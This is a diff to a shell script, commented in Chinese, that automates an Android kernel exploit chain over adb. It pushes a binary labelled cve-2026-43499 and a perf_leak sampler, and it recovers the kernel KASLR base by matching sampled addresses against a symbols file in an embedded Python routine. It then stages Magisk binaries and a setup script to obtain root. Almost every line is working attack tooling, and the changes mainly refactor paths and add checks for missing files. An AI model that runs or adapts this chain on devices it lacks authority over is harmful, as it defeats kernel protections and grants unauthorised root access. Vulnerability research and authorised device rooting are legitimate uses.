@@ -22,7 +22,13 @@ export MSYS2_ARG_CONV_EXCL='*'
 
 ADB="${REPRO_ADB:-adb}"   # 或 export REPRO_ADB=/path/to/adb
 HERE="$(cd "$(dirname "$0")" && pwd)"
+ROOT="$(cd "$HERE/.." && pwd)"
 BIN="$HERE/bin"
+LOGDIR="$HERE/logs"
+MAGISK_PAYLOAD="$HERE/magisk-payload"
+PAYLOAD_DIR="$HERE/payload"
+PERF_LEAK="${PERF_LEAK:-$BIN/perf_leak}"
+SYMBOLS="${SYMBOLS:-}"
 RDIR=/data/local/tmp/magisk-adb
 HU=/data/local/tmp/hu
 HU_BIN=/data/local/tmp/hu
@@ -88,7 +94,7 @@ if [ "$ALREADY" != "1" ] || [ "$DO_REBOOT" = "1" ]; then
   step "2/6 推二进制 + 泄露 KASLR（SLIDE_ONLY=1）"
   adbp "$BIN/cve-2026-43499" /data/local/tmp/cve_oxf.so >/dev/null 2>&1
   adbp "$BIN/hu" /data/local/tmp/hu >/dev/null 2>&1
-  "$ADB" shell "chmod 755 /data/local/tmp/cve_oxf.so /data/local/tmp/hu; rm -f /data/local/tmp/exp.log /data/local/tmp/.cve_miscfops_poison /data/local/tmp/slideout.log" >/dev/null 2>&1
+  "$ADB" shell "chmod 755 /data/local/tmp/cve_oxf.so /data/local/tmp/hu; rm -f /data/local/tmp/exp.log /data/local/tmp/slideout.log" >/dev/null 2>&1
   # 不跑 SLIDE_ONLY：实测同 boot 内先 SLIDE_ONLY 再提权会卡在 fk3。
   # EBG 用独立 slide-ebg.so 规避；我们直接走 perf_leak（外部采样、零内核副作用）。
   : > /data/local/tmp/slideout.log 2>/dev/null
@@ -97,24 +103,32 @@ if [ "$ALREADY" != "1" ] || [ "$DO_REBOOT" = "1" ]; then
   if [ -z "${BASE:-}" ]; then
     # slide 走 tracefs 可能被拒；回退到 perf_leak 采样
     say "  SLIDE_ONLY 失败（可能 tracefs 无权限），回退 perf_leak..."
+    if [ ! -f "$PERF_LEAK" ]; then
+      say "!! 缺 PERF_LEAK=$PERF_LEAK（可用 PERF_LEAK=/path/to/perf_leak 指定），退出"
+      exit 3
+    fi
+    if [ -z "$SYMBOLS" ] || [ ! -f "$SYMBOLS" ]; then
+      say "!! 缺 SYMBOLS（export SYMBOLS=/path/to/symbols.txt），退出"
+      exit 3
+    fi
     timeout 60 "$ADB" push "$PERF_LEAK" /data/local/tmp/perf_leak >/dev/null 2>&1
     "$ADB" shell "chmod 755 /data/local/tmp/perf_leak" >/dev/null 2>&1
     tag="ebg$$"
     "$ADB" shell "cd /data/local/tmp && for i in 1 2 3 4 5 6 7 8 9 10; do ./perf_leak 10 800 > $tag\$i.txt 2>/dev/null; done; cat $tag*.txt > ips_$tag.txt; rm -f $tag*.txt" >/dev/null 2>&1
     "$ADB" shell "cat /data/local/tmp/ips_$tag.txt 2>/dev/null" 2>&1 | tr -d '\r' > "$HERE/logs/ips_$tag.txt"
-    BASE=$(cd "$ROOT" && python - "$tag" <<'PYEOF'
-import sys, bisect, collections
+    BASE=$(SYMBOLS="$SYMBOLS" LOGDIR="$HERE/logs" python - "$tag" <<'PYEOF'
+import sys, bisect, collections, os
 tag=sys.argv[1]
 TB=0xffffffc010000000
 offs=[]
-for line in open(r"$SYMBOLS",encoding="utf-8",errors="ignore"):
+for line in open(os.environ["SYMBOLS"],encoding="utf-8",errors="ignore"):
     p=line.split()
     if len(p)<4 or p[2]!="FUNC": continue
     try: a=int(p[0],16)
     except: continue
     offs.append(a-TB)
 offs.sort()
-path="$LOGDIR/ips_"+tag+".txt"
+path=os.path.join(os.environ["LOGDIR"],"ips_"+tag+".txt")
 ips=sorted({int(l.strip(),16) for l in open(path) if len(l.strip())==16})
 n=len(ips)
 if n<50: print(""); raise SystemExit
@@ -163,12 +177,12 @@ if [ ! -f "$RDIR/magisk" ]; then
   say "  推送 payload..."
   "$ADB" shell "mkdir -p $RDIR/assets" >/dev/null 2>&1
   for f in magisk magisk32 magiskboot magiskinit magiskpolicy busybox; do
-    adbp "$BIN/magisk-payload/arm64-v8a/$f" "$RDIR/$f" >/dev/null 2>&1
+    adbp "$MAGISK_PAYLOAD/arm64-v8a/$f" "$RDIR/$f" >/dev/null 2>&1
   done
   for f in addon.d.sh app_functions.sh boot_patch.sh module_installer.sh uninstaller.sh util_functions.sh; do
-    adbp "$BIN/magisk-payload/assets/$f" "$RDIR/assets/$f" >/dev/null 2>&1
+    adbp "$MAGISK_PAYLOAD/assets/$f" "$RDIR/assets/$f" >/dev/null 2>&1
   done
-  adbp "$BIN/magisk-43499-device.sh" "$RDIR/setup.sh" >/dev/null 2>&1
+  adbp "$PAYLOAD_DIR/magisk-43499-device.sh" "$RDIR/setup.sh" >/dev/null 2>&1
 fi
 hrun "chmod -R 755 $RDIR" >/dev/null 2>&1
 
